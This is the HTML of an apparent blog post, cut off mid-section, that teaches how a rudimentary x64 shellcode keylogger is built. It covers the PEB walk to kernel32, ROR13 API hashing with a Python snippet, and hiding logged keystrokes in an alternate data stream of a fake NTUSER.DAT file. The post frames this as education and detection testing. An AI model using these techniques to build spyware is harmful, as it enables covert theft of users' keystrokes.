@@ -1,0 +1,1159 @@
+<!DOCTYPE html>
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en-us" lang="en-us">
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    
+
+
+
+
+
+
+
+
+
+
+    
+
+
+
+
+
+
+
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
+
+
+
+
+
+
+    
+    <meta http-equiv="content-type" content="text/html; charset=utf-8">
+
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+    
+    <link rel="icon" href=Fox.png>
+
+    
+    
+
+
+
+
+
+  
+
+
+
+
+
+  
+  
+  
+
+
+<!-- Open Graph image and Twitter Card metadata -->
+
+<title itemprop="name">SlyBits - x64 Shellcode: A Rudimentary Keylogger</title>
+<meta property="og:title" content=SlyBits&#32;-&#32;x64&#32;Shellcode:&#32;A&#32;Rudimentary&#32;Keylogger />
+<meta name="twitter:title" content=SlyBits&#32;-&#32;x64&#32;Shellcode:&#32;A&#32;Rudimentary&#32;Keylogger />
+<meta itemprop="name" content=SlyBits&#32;-&#32;x64&#32;Shellcode:&#32;A&#32;Rudimentary&#32;Keylogger />
+<meta name="application-name" content=SlyBits&#32;-&#32;x64&#32;Shellcode:&#32;A&#32;Rudimentary&#32;Keylogger />
+<meta property="og:site_name" content="My New Hugo Site" />
+
+
+<meta name="description" content="" />
+<meta itemprop="description" content="" />
+<meta property="og:description" content="" />
+<meta name="twitter:description" content="" />
+
+
+<base href="http://localhost:1313/posts/x64-keylogger-shellcode/" />
+<link rel="canonical" href="http://localhost:1313/posts/x64-keylogger-shellcode/" itemprop="url" />
+<meta name="url" content="http://localhost:1313/posts/x64-keylogger-shellcode/" />
+<meta name="twitter:url" content="http://localhost:1313/posts/x64-keylogger-shellcode/" />
+<meta property="og:url" content="http://localhost:1313/posts/x64-keylogger-shellcode/" />
+
+
+<meta property="og:updated_time" content="0001-01-01T00:00:00Z" />
+
+
+<link rel="sitemap" type="application/xml" title="Sitemap" href='http://localhost:1313/sitemap.xml' />
+
+<meta name="robots" content="index,follow" />
+<meta name="googlebot" content="index,follow" />
+
+
+
+  
+    <meta name="twitter:site" content="@slybits101" />
+    <meta name="twitter:creator" content="@slybits101" />
+
+<meta property="fb:admins" content="" />
+
+
+<meta name="apple-mobile-web-app-title" content="My New Hugo Site" />
+<meta name="apple-mobile-web-app-capable" content="yes" />
+<meta name="apple-mobile-web-app-status-bar-style" content="black" />
+
+
+
+
+
+
+<meta name="generator" content="Hugo 0.152.2">
+
+
+    
+    
+
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.607435cac0c3b4b44373c5634a7dd4f3b5b8f756061890d922e60e385c6d551f.css">
+
+
+    
+    <style>
+    body {
+        --sidebar-bg-color: #202020;
+        --sidebar-img-border-color: #515151;
+        --sidebar-p-color: #909090;
+        --sidebar-h1-color: #FFF;
+        --sidebar-a-color: #FFF;
+        --sidebar-socials-color: #FFF;
+        --text-color: #222;
+        --bkg-color: #FAF9F6;
+        --post-title-color: #303030;
+        --list-color: #5A5A5A;
+        --link-color: #268BD2;
+        --date-color: #515151;
+        --table-border-color: #E5E5E5;
+        --table-stripe-color: #F9F9F9;
+        --code-color: #000;
+        --code-background-color: #E5E5E5;
+        --code-block-color: #FFF;
+        --code-block-background-color: #272822;
+        --moon-sun-color: #FFF;
+        --moon-sun-background-color: #515151;
+    }
+    body.dark-theme {
+        --text-color: #EEE;
+        --bkg-color: #121212;
+        --post-title-color: #DBE2E9;
+        --list-color: #9D9D9D;
+        --link-color: #268BD2;
+        --date-color: #9A9A9A;
+        --table-border-color: #515151;
+        --table-stripe-color: #202020;
+        --code-color: #FFF;
+        --code-background-color: #515151;
+        --code-block-color: #FFF;
+        --code-block-background-color: #272822;
+    }
+    body {
+        background-color: var(--bkg-color);
+    }
+</style>
+
+</head>
+
+    <body class="">
+        <div class="wrapper">
+            <aside class="sidebar">
+    <div class="container sidebar-sticky">
+        <div class="light-dark" align="right">
+    <button class="btn-light-dark" title="Toggle light/dark mode">
+        <svg class="moon" xmlns="http://www.w3.org/2000/svg" width="1em" height="1em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M6 .278a.768.768 0 0 1 .08.858a7.208 7.208 0 0 0-.878 3.46c0 4.021 3.278 7.277 7.318 7.277c.527 0 1.04-.055 1.533-.16a.787.787 0 0 1 .81.316a.733.733 0 0 1-.031.893A8.349 8.349 0 0 1 8.344 16C3.734 16 0 12.286 0 7.71C0 4.266 2.114 1.312 5.124.06A.752.752 0 0 1 6 .278z"/>
+        </svg>
+        <svg class="sun" xmlns="http://www.w3.org/2000/svg" width="1em" height="1em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M8 12a4 4 0 1 0 0-8a4 4 0 0 0 0 8zM8 0a.5.5 0 0 1 .5.5v2a.5.5 0 0 1-1 0v-2A.5.5 0 0 1 8 0zm0 13a.5.5 0 0 1 .5.5v2a.5.5 0 0 1-1 0v-2A.5.5 0 0 1 8 13zm8-5a.5.5 0 0 1-.5.5h-2a.5.5 0 0 1 0-1h2a.5.5 0 0 1 .5.5zM3 8a.5.5 0 0 1-.5.5h-2a.5.5 0 0 1 0-1h2A.5.5 0 0 1 3 8zm10.657-5.657a.5.5 0 0 1 0 .707l-1.414 1.415a.5.5 0 1 1-.707-.708l1.414-1.414a.5.5 0 0 1 .707 0zm-9.193 9.193a.5.5 0 0 1 0 .707L3.05 13.657a.5.5 0 0 1-.707-.707l1.414-1.414a.5.5 0 0 1 .707 0zm9.193 2.121a.5.5 0 0 1-.707 0l-1.414-1.414a.5.5 0 0 1 .707-.707l1.414 1.414a.5.5 0 0 1 0 .707zM4.464 4.465a.5.5 0 0 1-.707 0L2.343 3.05a.5.5 0 1 1 .707-.707l1.414 1.414a.5.5 0 0 1 0 .708z"/>
+        </svg>
+    </button>
+</div>
+
+        <div class="sidebar-about">
+    <h1 class="brand">
+        
+            <a href="http://localhost:1313/">
+                <img src="/images/slybits.png" alt="brand image">
+            </a>
+        
+        
+            <a href="http://localhost:1313/">
+                <h1>SlyBits</h1>
+            </a>
+        
+    </h1>
+    <p class="lead">
+    Low-level Tinkering
+    </p>
+</div>
+
+        <nav>
+    <ul class="sidebar-nav">
+		
+			
+				
+					<li><a href="/">Home</a></li>
+				
+			
+		
+			
+		
+
+	
+        
+        
+        
+        
+            
+
+            
+                
+                
+            
+            
+                
+                
+                        
+                
+            
+                
+                
+            
+        
+        
+            
+
+            
+                
+                
+                    <li class="heading">
+                        <a href="/posts/">Posts</a>
+                    </li>
+                    
+                        <li class="sub-heading">
+                            Recent
+                        </li>
+                        
+                            <li class="bullet">
+                                <a href="http://localhost:1313/posts/win-kernel-debug-on-mac/">Windows Kernel Debugging on a MacBook</a>
+                            </li>
+                        
+                            <li class="bullet">
+                                <a href="http://localhost:1313/posts/x64-keylogger-shellcode/">x64 Shellcode: A Rudimentary Keylogger</a>
+                            </li>
+                        
+                    
+                
+            
+            
+                
+                
+                        
+                
+            
+                
+                
+            
+        
+
+    </ul>
+</nav>
+
+        
+
+
+    <a target="_blank" class="social" title="LinkedIn" href="https://linkedin.com/in/kareem-rufai">
+        <svg xmlns="http://www.w3.org/2000/svg" width="1em" height="1.2em" viewBox="0 0 448 512">
+            <path fill="currentColor" d="M416 32H31.9C14.3 32 0 46.5 0 64.3v383.4C0 465.5 14.3 480 31.9 480H416c17.6 0 32-14.5 32-32.3V64.3c0-17.8-14.4-32.3-32-32.3zM135.4 416H69V202.2h66.5V416zm-33.2-243c-21.3 0-38.5-17.3-38.5-38.5S80.9 96 102.2 96c21.2 0 38.5 17.3 38.5 38.5c0 21.3-17.2 38.5-38.5 38.5zm282.1 243h-66.4V312c0-24.8-.5-56.7-34.5-56.7c-34.6 0-39.9 27-39.9 54.9V416h-66.4V202.2h63.7v29.2h.9c8.9-16.8 30.6-34.5 62.9-34.5c67.2 0 79.7 44.3 79.7 101.9V416z"/>
+        </svg>
+    </a>
+
+
+    <a target="_blank" class="social" title="Twitter" href="https://twitter.com/slybits101">
+        <svg xmlns="http://www.w3.org/2000/svg" width="1.2em" height="1.2em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M5.032 14.286c6.037 0 9.34-4.837 9.34-9.032c0-.137 0-.274-.01-.41A6.56 6.56 0 0 0 16 3.2c-.6.256-1.235.425-1.885.5a3.207 3.207 0 0 0 1.443-1.757c-.645.37-1.35.63-2.085.77a3.322 3.322 0 0 0-1.862-.958a3.384 3.384 0 0 0-2.082.334a3.223 3.223 0 0 0-1.442 1.49a3.08 3.08 0 0 0-.208 2.03a9.57 9.57 0 0 1-3.747-.963a9.269 9.269 0 0 1-3.018-2.354a3.086 3.086 0 0 0-.36 2.314c.189.787.68 1.475 1.376 1.924a3.344 3.344 0 0 1-1.49-.398v.04c0 .734.263 1.444.743 2.01a3.3 3.3 0 0 0 1.89 1.102c-.483.128-.99.146-1.482.055a3.19 3.19 0 0 0 1.168 1.577a3.36 3.36 0 0 0 1.9.627A6.732 6.732 0 0 1 0 12.86a9.527 9.527 0 0 0 5.032 1.423"/>
+        </svg>
+    </a>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+    <a target="_blank" class="social" title="Email" href="mailto://slybits@outlook.com">
+       <svg xmlns="http://www.w3.org/2000/svg" width="1em" height="1.2em" viewBox="0 0 485.211 485.211">
+            <path fill="currentColor" d="M301.393,241.631L464.866,424.56H20.332l163.474-182.928l58.801,51.443L301.393,241.631z M462.174,60.651H23.027 l219.579,192.142L462.174,60.651z M324.225,221.67l160.986,180.151V80.792L324.225,221.67z M0,80.792v321.029L160.972,221.64 L0,80.792z"/>
+       </svg>
+    </a>
+
+
+
+
+        <p class="footnote">
+    <br>
+    &copy; 2026 SlyBits. All rights reserved.
+</p>
+
+  </div>
+</aside>
+
+            <main class="content container">
+                <div class="post">
+  <div class="info">
+  <h1 class="post-title">
+    <a href="http://localhost:1313/posts/x64-keylogger-shellcode/">x64 Shellcode: A Rudimentary Keylogger</a>
+  </h1>
+
+  <div class="headline">
+    <div>
+      
+      
+      <span> - </span>
+      <span class="reading-time">
+        
+          
+        
+
+        <span>32 mins read</span>
+      </span>
+    </div>
+
+    
+  </div>
+
+  
+  
+
+  
+</div>
+
+  <p><img src="images/klog.png" alt="Klog"></p>
+<p><em><strong>Disclaimer</strong></em><br>
+Just as expressed in the title, this keylogger is really a rudimentary one, not useful for any proper attack whatsoever. However, being fully aware that there are geniuses in the world, gifted with the extensive insight and crazy ability to whip up a Chimera from literal scraps, I feel I must say this:<br>
+<em>&ldquo;This post is solely for educational purpose, do not use the knowledge gained or repurpose any parts of the code for malicious activities. If you do, you are on your own.<br>
+A word is enough for the wise, but I&rsquo;ll leave you with two: <strong>Act Responsibly!</strong>&rdquo;</em></p>
+<p>  </p>
+<h2 id="prologue">Prologue</h2>
+<p>Once upon a couple of years ago, a colleague of mine authored some keylogger detections and specifically asked for an assembly-level keylogger for testing. Well, having just aced through OSED some months prior, I was brimming with confidence and swooped on to the challenge with sheer giddiness, and the rest was history; history in the sense that&hellip;..<em>it failed woefully</em>.<br>
+What’s more, he was kind enough (or maybe not) to spare my blushes, by not informing me until much later that it didn’t work and was breaking the sandbox.</p>
+<p>Well, with some time on my hands lately, I decided to revisit this code and even ported it to 64bits assembly for good measure. An ideal way to create custom shellcode is to actually write your code in assembly first, after which it can then be converted into the much desired shellcode. You can think of shellcodes as the byte representations of your constructed assembly code.<br>
+In essence, what I&rsquo;m hoping to convey, which you probably have figured out already is that, the bulk of this post is going to focus on assembly code&hellip;..even though the title mentions shellcode.</p>
+<p>Writing code in assembly is pure bliss, you get to conceptualize and define the <strong>exact</strong> instructions that you want the CPU to execute, offering way more control than coding in a high-level language, and then leaving its fate and optimization in the hands of the compiler.</p>
+<p>Don&rsquo;t get me wrong, compilers are great and very efficient at what they do, but in some specific edge cases in computing (like shellcoding), nothing beats cutting off the middleman, provided you can abide by certain rules of the game.<br>
+Now, in the case of MASM x64 assembly, the basic rules are:</p>
+<ul>
+<li><strong>Function Arguments:</strong> the first 4 arguments of a given WinAPI function are to be passed into the RCX, RDX, R8 and R9 registers respectively. Any remaining arguments should be pushed to the stack in a reverse order fashion. For illustration, look at the image below</li>
+</ul>
+<p><img src="images/createfile.png" alt="CreateFile Prototype"></p>
+<ul>
+<li><strong>Stack Shadow Space:</strong> after putting the function arguments in their appropriate locations, ensure to allocate at least 0x20bytes of shadow space on the stack right before the actual function call. Omitting this will cause a function call failure, except in specific cases like <strong>GetLastError</strong> where the function simply parses structures like the PEB.</li>
+<li><strong>Stack Alignment:</strong> ensure that the stack is 16bytes aligned before making a function call; meaning make your total stack push a multiple of 16. In the case of <strong>CreateFileA</strong> where the last 3 arguments (8bytes size each) are pushed to the stack, the total bytes pushed here is 24bytes which is not a multiple of 16 and as such, the stack will be misaligned until an additional 8bytes push is done.<br>
+Instructions like <strong>xor r13, r13</strong>; <strong>push r13</strong> should help here.</li>
+<li><strong>Custom Function:</strong> if you have to create one, ensure you have a function prologue and epilogue, where whatever you do in the prologue like reserving stack memory, saving register states, etc. is undone in the epilogue by releasing the allocated stack memory and restoring the original register values.</li>
+</ul>
+<p><img src="images/custfunc.png" alt="Custom Function"></p>
+<p>Other informational, but still important details include</p>
+<ul>
+<li><strong>Registers:</strong> there are 16 general purpose registers; RAX,  RBX,  RCX,  RDX,  RSI,  RDI,  RBP,  RSP and R8 through R15. Out of these 16, RAX, RCX, RDX, R8-R11 are volatile, so if you need the values in them for later use, make sure to save them somewhere else before they are overwritten. Finally, the return value after every function call will always be in RAX.</li>
+<li><strong>Usermode Shellcode:</strong> if you intend to use the output as shellcode (which it is in this case), then it is important that the code is position independent, and there must be no null bytes (<strong>/x00</strong>) in the output.</li>
+<li><strong>Stack:</strong> The stack is a data storage area associated with a thread. As a &ldquo;data store&rdquo;, its worth lies in available storage space. You can think of it as an empty bucket, where each time you put liquid (or data) in that bucket, the available empty space reduces. The stack is tracked by two registers; RBP and RSP. The first always point to the base (or beginning) of the stack and the latter always tracks or points to the last data just added to the stack.<br>
+Instructions associated with the stack include <strong>PUSH</strong>; <strong>SUB RSP, 0xn</strong>; <strong>POP</strong>; <strong>ADD RSP, 0xn</strong> . The first two instructions bring about a reduction in available stack space while the last two instructions increase the available stack space.</li>
+</ul>
+<p>For convenience, the keylogger code has been split into subsections based on functionality. Each part features a <em><strong>Summary</strong></em>, which offers a high level overview on what the code block does in the grand scheme of things. The <em><strong>Analysis</strong></em> portion provides a deeper dive on instructions or blocks that the author believes may not be straightforward to understand for some, and as such requires context or explanation.<br>
+It is my hope that this post helps the reader build or solidify the understanding, ability and confidence needed in writing assembly code.</p>
+<p>  
+  </p>
+<h2 id="part-1---kernel32-where-are-thou">Part 1 - Kernel32, Where are thou?:</h2>
+<h3 id="summary">Summary:</h3>
+<p>If you’ve taken the WUMED course from Offsec or maybe analyzed Msfvenom’s shellcode, then this part should look familiar. In summary, what this code block does is parse structures associated with its own process for the memory address of the kernel32.dll library.<br>
+Kernel32 is an essential Windows library that all processes map into their memory space before they are <em>legitimately</em> able to carry out their core functions.</p>
+<p><img src="images/kernel32.png" alt="Finding Kernel32"></p>
+<h3 id="analysis">Analysis</h3>
+<p><em><strong>Lines 12 - 14:</strong></em> The first 3 instructions basically reserves 0x610 bytes of stack space.</p>
+<p><em><strong>Lines 17 &amp; 18:</strong></em> <code>+0x060 ProcessEnvironmentBlock : Ptr64 _PEB</code><br>
+These show RCX being zeroed out and then subsequently used as an offset along with the value 0x60 into the <strong>gs</strong> register.<br>
+The <strong>GS</strong> register is a special register where the computer stores the Thread Environment Block (TEB) of the current thread. At offset 0x60bytes into this TEB structure is the Process Environment Block (PEB); a structure that contains copious information about the current running process.<br>
+In essence, line 18 extracts and stores the PEB into the RSI register.<br>
+By the way, you can think of structures as containers that holds essential data.</p>
+<p><em><strong>Line 19:</strong></em> <code>+0x018 Ldr : Ptr64 _PEB_LDR_DATA</code><br>
+0x18bytes into the PEB (stored in RSI) is the <em><strong>Ldr</strong></em>; a pointer to another structure (_PEB_LDR_DATA), which tracks all DLLs loaded into the process. Here, the RSI is updated to the Ldr.</p>
+<p><em><strong>Line 20:</strong></em> <code>+0x030 InInitializationOrderModuleList : _LIST_ENTRY</code><br>
+0x30bytes into the _PEB_LDR_DATA (<strong>Ldr</strong>) is the pointer to <em><strong>InInitializationOrderModuleList</strong></em>. This is a doubly linked list that holds the information of loaded DLLs based on the order they were initialized. Its value is extracted and saved into RSI.</p>
+<p><em><strong>Line 23:</strong></em> <code>+0x010 DllBase</code><br>
+Now, this InInitializationOrderModuleList currently saved in RSI is originally a member of the <code>_LDR_DATA_TABLE_ENTRY</code> structure. 0x10bytes from its position in this structure is another member called <em><strong>DllBase</strong></em>, which essentially is the memory address of the DLL currently at the top of the linked list. This address was obtained and saved into RBX</p>
+<p><em><strong>Lines 24 - 26:</strong></em> <code>BaseDllName.Buffer</code><br>
+Some arithmetic was done to obtain 0x40, which was then used as an offset from <em><strong>InInitializationOrderModuleList</strong></em> in RSI.
+To break this down, 0x38bytes from InInitializationOrderModuleList is a member called <em><strong>BaseDllName</strong></em>. It is a pointer to a _UNICODE_STRING structure. 0x8bytes into the Unicode structure is <em><strong>Buffer</strong></em>; which contains the actual string or value for the <em><strong>BaseDllName</strong></em>.<br>
+So 0x38 + 0x8 = 0x40 and in Line 26, this 0x40 was used as an offset to <em><strong>InInitializationOrderModuleList</strong></em> to extract and store the pointer to the Unicode formatted name of the current DLL into RDI</p>
+<p><em><strong>Lines 27 - 28:</strong></em>
+RCX gets zeroed out again and the next DLL in the <code>InInitializationOrderModuleList</code> linked list is placed in RSI</p>
+<p><em><strong>Lines 29 - 30:</strong></em>
+Two bytes at offset 12 into the Unicode-formatted DLL name stored in RDI was checked to see if it matches zeroes. If there is no match, line 30 gives the directive to jump back to line 23 and repeat the process of the next DLL name extraction to be used for the next comparison.<br>
+However if there is a match, then it means Kernel32.dll has been found.</p>
+<p><strong>Confused??:</strong> The string &ldquo;kernel32.dll&rdquo; is 12 by count, and the computer appends nulls or zeroes to mark the end of every given string. This means if the buffer contained &ldquo;kernel32.dll&rdquo; at the point of check, then the computer (which starts its count from 0) would have appended nullbytes (\x00) at position or offset 12. Also since the check was made against a Unicode string which normally has \x00 appended to each character, then the size of the nullbytes checked was two.</p>
+<p><strong>FoolProof??:</strong> not entirely, this logic here would match against any DLL name whose count is 12, say ADVAPI32.dll, so a potential risk.</p>
+<p><strong>Why it is Reliable:</strong> Recall, that the DLL name was pulled from the top of a linked list which is used to track DLLs according to how they were initialized in a process, within which kernel32.dll, a critical DLL is almost always in the top two initialized. This means as long as Windows doesn’t drastically change its core architecture and logic, we will always hit kernel32 before any other DLL with a name count of 12.</p>
+<p>Here is a relationship map depicting the structure walk for this subsection.</p>
+<p><img src="images/relmap.png" alt="Relationship Map"></p>
+<p>  </p>
+<p>  </p>
+<h2 id="part-2---find_functions-relative-address">Part 2 - find_function’s Relative Address</h2>
+<h3 id="summary-1">Summary:</h3>
+<p>The core purpose of this code block is basically to obtain the relative address of <em><strong>find_function</strong></em>. Worth pointing out is that the purpose of find_function itself is to parse a given module (DLL) passed to it in the RBX register and then extract the memory address of any specified function.</p>
+<p><img src="images/tramp.png" alt="Trampoline"></p>
+<h3 id="analysis-1">Analysis</h3>
+<p><em><strong>Line 32 and 41:</strong></em>
+The code here basically uses JMP instruction to jump to line 41 where a CALL is made to the code at line 36.<br>
+So, in assembly, when a CALL is made, the address of the next instruction following the line where the call is made from, is usually stored on the top of the stack as the return address. In essence when the call in line 41 was made, the address of find_function immediately gets put at the top of the stack as the return address.</p>
+<p><em><strong>Line 36:</strong></em>
+This is the first line of the called function. It basically takes the value at the top of the stack (Return Address; find_function’s relative address) and stores it in the RSI register</p>
+<p><em><strong>Line 37:</strong></em>
+Then this line stores this value at a place on the stack, referenced by RBP+0x8</p>
+<p><em><strong>Line 38:</strong></em>
+Then execution jumps away to another location in the code</p>
+<p>  </p>
+<p>  </p>
+<h2 id="part-3---addressofnames-and-numberofnames">Part 3 - AddressofNames and NumberofNames</h2>
+<h3 id="summary-2">Summary:</h3>
+<p>The <em><strong>AddressofNames</strong></em> and <em><strong>NumberofNames</strong></em> are both fields in a PE file (eg. DLL). The first of the two is where the names of functions exported by the DLL are stored, while the latter contains the count of these exported functions. Each number in NumberofNames has a direct mapping to a specific function in AddressofNames.
+To get to these two fields, the code performs some PE structure parsing.</p>
+<p><img src="images/addnumnam.png" alt="AddNumofNames"></p>
+<h3 id="analysis-2">Analysis</h3>
+<p><em><strong>Line 54:</strong></em> <code>+0x3c e_lfanew : UINT4B</code><br>
+The base address of kernel32.dll stored in RBX from previous stage was accessed at offset 0x3c to obtain <em><strong>e_lfanew</strong></em>; a pointer to <em>NT Headers</em> and then saved to EDI in line 57</p>
+<p><em><strong>Line 58 - 60:</strong></em> <code>IMAGE_EXPORT_DIRECTORY</code><br>
+Here ECX which contains 0x88 was added to EDI to obtain the field <em><strong>OptionalHeader.DataDirectory</strong></em>.
+Then in Line 59, this value was used with the base address of kernel32 in RBX to obtain the RVA of the Export Address Table.
+Finally, in line 60, the extracted RVA was then added to kernel32.dll’s base address with the result saved in RDI</p>
+<p><em><strong>Line 63 - 67:</strong></em><br>
+With the actual memory address of kernel32.dll’s Export Address Table in RDI, 0x20 in RCX was used as an offset into RDI to obtain the RVA of AddressofNames. In line 66, this RVA was then converted to VMA by adding the base address of kernel32.dll and ultimately saved to the stack in line 67.
+Line 65 shows that the value stored at offset 0x18 into the Export Address Table (NumberofNames) was extracted and stored in ECX.</p>
+<p><strong>RVA</strong> - Relative Virtual Memory is the offset of a particular field from a module’s base address<br>
+<strong>VMA</strong> - Virtual Memory Address is the actual address of that field in memory. <em><strong>VMA = ModuleBase + RVA</strong></em></p>
+<p><img src="images/ofrelmap.png" alt="RelMap">
+Relationship Map showing the strucuture walk</p>
+<p>  </p>
+<p>  </p>
+<h2 id="part-4---ror13-hash-computation">Part 4 - ROR13 Hash Computation</h2>
+<h3 id="summary-3">Summary:</h3>
+<p>This section of the code basically picks each function name from the AddressofNames field and performs a ROR13 hash computation on the byte representation of each letter in the function name. Once this hashing is done, it compares the result with the hash passed to it on the stack for a match. It repeats this process until a match is found or the function names are exhausted; to which it returns null in such a case.</p>
+<p><img src="images/comphash.png" alt="Hashcomp"></p>
+<h3 id="analysis-3">Analysis</h3>
+<p><em><strong>Lines 70 -72:</strong></em>
+At this point, RCX contains the <em><strong>NumberofNames</strong></em>. The first instruction gives a directive to jump out of the hashing loop to <em><strong>compute_hash_finished</strong></em> if RCX is zero. Then line 71 reduces the total number in RCX by 1. In line 72, the AddressofNames VMA is restored into RAX</p>
+<p><em><strong>Line 73 - 74:</strong></em>
+Recall that the number at a given index in <em><strong>NumberofNames</strong></em> has a direct matching with a function name at that same index in <em><strong>AddressofNames</strong></em>. Hence, the current number in RCX was used as an offset into RAX (AddressofNames) to extract the RVA of the associated function stored there.
+Then in line 74, the actual memory address of the said function was obtained by adding the RSI (RVA) to RBX (<em><strong>DllBase</strong></em>)</p>
+<p><em><strong>Lines 77 - 79</strong></em>
+The instructions here basically prepares the necessary registers for string iteration in bytes</p>
+<p><em><strong>Lines 82 - 84:</strong></em>
+With RSI containing the memory address of a specific function’s name, each byte representation of the string in that memory location is loaded into AL (lowest byte space in RAX register). Whatever is loaded is checked in line 83 to see if it is NULL, in which case line 84 gives the directive for further computing in this section to end.</p>
+<p><em><strong>Line 85 - 86:</strong></em>
+Of course if it is not NULL, then a ROR operation is performed. ROR is a bit level operation where the bits of a given bytes are rotated in a rightwards direction for a specified iteration and would often wrap around into the leftmost side if the number of rotation specified is high enough. In this ROR case, the bits movement is done 13 times for each byte moved into AL sub-register until the null-byte for string termination is encountered.</p>
+<p> </p>
+<p> </p>
+<h2 id="part-5---hash-comparison-and-return">Part 5 - Hash Comparison and Return</h2>
+<h3 id="summary-4">Summary:</h3>
+<p>As the name implies, this section of the code performs comparison between the hash passed by the user and the one generated by the ROR operation, for a match. If there is a match, it obtains the memory address of the function’s code and returns it. If it doesn’t match, the code jumps back to the procedure in Part 4 above to perform a ROR13 hashing on another function name on the list.</p>
+<p><img src="images/hashpare.png" alt="Hashpar"></p>
+<h3 id="analysis-4">Analysis</h3>
+<p><em><strong>Lines 92 - 93:</strong></em>
+The fully hashed name is checked against the hash passed through the stack. In Line 93, if there is no match, the code jumps back into <em><strong>find_function_loop</strong></em> to hash the next function in the AddressofNames field.<br>
+If there is a match, execution continues to the next line.</p>
+<p><em><strong>Lines 94 - 95:</strong></em>
+RDI still contains the Export Address Table (<code>_IMAGE_EXPORT_DIRECTORY</code>) structure from line 59, and offset 0x24 from its base was accessed to obtain the RVA of AddressofNameOrdinals member, which was subsequently converted to VMA in line 95 and saved into RDX.<br>
+AddressOfNameOrdinals contains ordinals that has a one-to-one match with each of a DLL’s exported functions.</p>
+<p><em><strong>Line 96:</strong></em>
+The current index (RCX) of the desired function (because there is a name hash that matches the computed ROR13 hash) is then used to obtain the 2bytes ordinal of the desired function from AddressOfNameOrdinals (RDX) and saved in CX (or RCX specifically)</p>
+<p><em><strong>Lines 97 - 98:</strong></em>
+RDI containing the Export Address Table is accessed at offset 0x1c to extract the AddressofFunction’s RVA. This RVA is then converted to VMA in line 98.</p>
+<p><em><strong>Line 99 - 101:</strong></em>
+Finally, RCX which now contains the ordinal of the desired function is used as an offset into the AddressofFunctions VMA to extract the 4bytes RVA value in that location.<br>
+Line 100 converts this RVA to VMA by adding it to the DllBase (RBX), and we will now have the actual address of any given function whose hash is passed in for resolving.<br>
+Line 101 shows the code overwriting a location on the stack with the resolved function’s address. This location belongs to RAX which was pushed to stack prior to Part 3 from above, however the analysis was skipped because it is relatively easy to understand.<br>
+After the overwrite in line 101, the registers are popped back from the stack and RAX now has the function address, which is then returned to the caller.<br>
+Feel free to track these parts in the full code shared at the end of the post.</p>
+<p> </p>
+<p> </p>
+<h2 id="part-6---resolving-api-functions">Part 6 - Resolving API Functions</h2>
+<h3 id="summary-5">Summary:</h3>
+<p>As the name implies, this part is all about resolving all the needed WinAPI functions, using the previously discussed sections (Parts 3 -5). These are the functions that will be used in setting up and capturing the keystrokes.</p>
+<p><img src="images/resolve.png" alt="Resolv"></p>
+<h3 id="analysis-5">Analysis</h3>
+<p>Starting from line 116, the codes resolve specific functions from kernel32.dll, currently stored in RBX, using the ROR13 API Hashing method. Each function name hash is generated through a python code mostly similar to this snippet below</p>
+<pre tabindex="0"><code>def ror_str(byte, count):
+    binb = numpy.base_repr(byte, 2).zfill(64)
+    while count &gt; 0:
+        binb = binb[-1] + binb[0:-1]
+        count -= 1
+    return (int(binb, 2))
+
+    edx = 0x00
+    ror_count = 0
+    for eax in esi:
+        edx = edx + ord(eax)
+        if ror_count &lt; len(esi)-1:
+            edx = ror_str(edx, 0xd)
+        ror_count += 1
+    print(hex(edx))
+</code></pre><p>Here, an exact function name as declared on MSDN (like <em><strong>LoadLibraryA</strong></em>) is passed in and the python script spits out an equivalent ROR13 hash output. This output is then moved to the R8 register, pushed to the stack and our custom function (<em>find_function</em>) which was previously saved at RBP+0x8 (<em>Part 2 Line 37</em>) is called. This call then uses the previously discussed <em>Parts 3 through 5</em> to obtain the VMA of the desired function (LoadLibraryA) and returns it in RAX. After the return, the resolved VMA is then saved to a location on the stack.<br>
+This process will always work as long as the DllBase for the DLL that houses the function is stored in RBX and the hash passed in was correctly generated. Such can be seen when resolving from other DLLs like Advapi32, Userenv, User32 later in the code.</p>
+<p> </p>
+<p> </p>
+<h2 id="part-7---logfile-setup">Part 7 - Logfile Setup</h2>
+<h3 id="summary-6">Summary:</h3>
+<p>At this stage, we have resolved all our required functions, and the next step is to basically use them for our core aim. For every keystroke captured, we need a place to write them to, so it makes sense to have this place ready prior to capturing. In our case, we have chosen the NTUSER.DAT file. The original NTUSER.DAT file is a hidden and well-known file normally used by the system, so we will masquerade as this file in the Downloads folder and write the keystrokes to its <em>$DATA</em> ADS stream. This way the recorded keystrokes won’t be easily visible.<br>
+The implementation for all these involves obtaining a Token using OpenProcessToken, then the token is used with ExpandEnvironmentStringsForUserA to dynamically construct the absolute location for the $DATA ADS stream. Finally the constructed stream is created or opened for writing to using CreateFileA</p>
+<h3 id="analysis-6">Analysis</h3>
+<p><em><strong>Obtain_Process_Token:</strong></em>
+<img src="images/getoken.png" alt="Token"></p>
+<p>Using the <a href="https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-openprocesstoken" target="_blank">OpenProcessToken</a> prototype as defined on MSDN:</p>
+<p><code>processHandle</code> - the current process’s handle was moved from the stack to RCX.</p>
+<p><code>desiredAccess</code> - RDX was nulled out, and 0xf was stored in it as the DesiredAccess parameter. This <strong>0xf</strong> value is a mask representing <em>TOKEN_IMPERSONATE | TOKEN_QUERY | TOKEN_DUPLICATE</em></p>
+<p><code>tokenHandle</code> - The address to an empty space on the stack was moved into R8 to store the returned token handle.</p>
+<p>Then the <em>OpenProcessToken</em> API stored at RBP+50 was called and finally, the retuned token was moved into R8 for subsequent use</p>
+<p> </p>
+<p><em><strong>Expand_Env_Var:</strong></em></p>
+<p><img src="images/expandvar.png" alt="ExpandVar"></p>
+<p>Using the defined prototype for <a href="https://learn.microsoft.com/en-us/windows/win32/api/userenv/nf-userenv-expandenvironmentstringsforusera" target="_blank">ExpandEnvironmentStringsForUserA</a> by MSDN:</p>
+<p><code>hToken</code> - the token in R8 was moved to RCX</p>
